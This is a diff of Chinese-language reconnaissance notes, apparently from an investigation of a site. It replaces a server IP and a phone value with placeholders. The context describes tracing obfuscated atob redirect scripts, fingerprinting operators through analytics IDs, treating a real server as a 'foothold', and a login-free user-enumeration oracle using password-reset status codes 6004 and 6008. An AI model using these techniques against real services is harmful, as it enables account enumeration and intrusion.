@@ -16,7 +16,7 @@ else { var url = "https://<真站>"; 注入全屏 iframe }
 
 ⇒ **静态壳不等于没目标。** 必查：①每个 `<script src>`（尤其 `ad.js`/`tj.js`/`g.js` 这类小文件）；②外壳页里的 `atob('…')` 混淆串（本案解出下一跳 `https://lb.<域>/jump.js`）；③统计 ID（百度统计 32 位 hash）当运营方指纹跨站关联。
 
-同一台机器（`103.80.19.182`）还挂着 Z-BlogPHP + 中文导航站，是**真实服务器**（非 CDN），可作为独立落脚点。
+同一台机器（`198.51.100.182`）还挂着 Z-BlogPHP + 中文导航站，是**真实服务器**（非 CDN），可作为独立落脚点。
 
 ---
 
@@ -142,7 +142,7 @@ POST /site/api/v1/configuration/preInfo   # 无鉴权
 ## 7. 用户存在性 oracle（免登录、精确）
 
 ```http
-POST /site/api/v1/user/forgetByPhone/twoVe2   {"name":"<用户名>","phone":"<PHONE-REDACTED>","code":"123456"}
+POST /site/api/v1/user/forgetByPhone/twoVe2   {"name":"<用户名>","phone":"13800138000","code":"123456"}
 → 不存在的账号 : {"message":"用户不存在","status_code":6004}
 → 存在的账号   : {"message":"账号和手机不匹配","status_code":6008}   ← 6004 vs 6008 即判据
 ```
